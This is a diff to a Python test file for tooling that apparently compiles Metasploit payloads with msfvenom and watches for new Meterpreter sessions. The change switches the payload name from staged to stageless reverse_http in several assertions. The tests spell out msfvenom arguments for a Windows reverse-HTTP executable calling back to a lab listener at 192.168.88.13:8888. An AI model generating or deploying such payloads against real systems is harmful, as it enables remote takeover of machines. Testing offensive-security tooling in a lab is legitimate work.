@@ -60,7 +60,7 @@ def test_metasploit_callback_registered_and_example_config_loads():
     module = _load_agent_compile()
     parsed = module.parse_args(cfg.build_command[1:])
     assert parsed.root == "."
-    assert parsed.payload == "windows/x64/meterpreter/reverse_http"
+    assert parsed.payload == "windows/x64/meterpreter_reverse_http"
     assert parsed.lhost == "192.168.88.13"
     assert parsed.lport == 8888
     assert parsed.format == "exe"
@@ -218,7 +218,7 @@ def test_metasploit_callback_snapshot_and_wait_for_new_session():
                 "tunnel_local": "192.168.88.13:8888",
                 "tunnel_peer": "192.168.88.14:53381",
                 "via_exploit": "exploit/multi/handler",
-                "via_payload": "payload/windows/x64/meterpreter/reverse_http",
+                "via_payload": "payload/windows/x64/meterpreter_reverse_http",
                 "desc": "Meterpreter",
                 "info": "hacker @ WIN11",
                 "workspace": "",
@@ -362,7 +362,7 @@ def test_metasploit_agent_compile_builds_msfvenom_command(tmp_path):
     args = module.parse_args(
         [
             "--root", str(root),
-            "--payload", "windows/x64/meterpreter/reverse_http",
+            "--payload", "windows/x64/meterpreter_reverse_http",
             "--lhost", "192.168.88.13",
             "--lport", "8888",
             "--format", "exe",
@@ -425,7 +425,7 @@ def test_metasploit_agent_compile_runs_candidate_msfvenom(tmp_path, capsys):
         [
             "--root", str(root),
             "--ruby", str(fake_ruby),
-            "--payload", "windows/x64/meterpreter/reverse_http",
+            "--payload", "windows/x64/meterpreter_reverse_http",
             "--lhost", "192.168.88.13",
             "--lport", "8888",
             "--format", "exe",
@@ -438,7 +438,7 @@ def test_metasploit_agent_compile_runs_candidate_msfvenom(tmp_path, capsys):
     assert meta["bundle"] == str(root / "Gemfile")
     assert meta["args"][:5] == [
         "-p",
-        "windows/x64/meterpreter/reverse_http",
+        "windows/x64/meterpreter_reverse_http",
         "LHOST=192.168.88.13",
         "LPORT=8888",
         "-f",
